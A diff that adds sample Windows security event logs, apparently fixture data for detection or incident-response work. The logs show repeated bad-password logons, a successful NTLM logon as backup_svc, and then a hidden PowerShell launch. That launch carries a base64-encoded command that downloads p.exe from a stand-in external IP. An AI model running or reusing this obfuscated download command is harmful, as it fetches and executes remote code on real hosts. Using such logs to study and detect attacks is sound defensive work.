@@ -1,0 +1,5 @@
+2026-12-22 02:21:05 | EventID=4625 | Host=SRV-WIN-FILE01 | Account=Administrator | LogonType=3 | SrcIP=10.0.10.20 | Status=0xC000006A (Bad Password)
+2026-12-22 02:21:08 | EventID=4625 | Host=SRV-WIN-FILE01 | Account=Administrator | LogonType=3 | SrcIP=10.0.10.20 | Status=0xC000006A (Bad Password)
+2026-12-22 02:21:12 | EventID=4625 | Host=SRV-WIN-FILE01 | Account=backup_svc    | LogonType=3 | SrcIP=10.0.10.20 | Status=0xC000006A (Bad Password)
+2026-12-22 02:21:19 | EventID=4624 | Host=SRV-WIN-FILE01 | Account=backup_svc    | LogonType=3 | SrcIP=10.0.10.20 | AuthPkg=NTLM
+2026-12-22 02:22:04 | EventID=4688 | Host=SRV-WIN-FILE01 | Account=backup_svc    | ParentProcess=cmd.exe | NewProcess=powershell.exe | CommandLine="powershell.exe -NoP -W Hidden -EncodedCommand Y3VybCBodHRwOi8vMjAzLjAuMTEzLjU0L3AuZXhl"
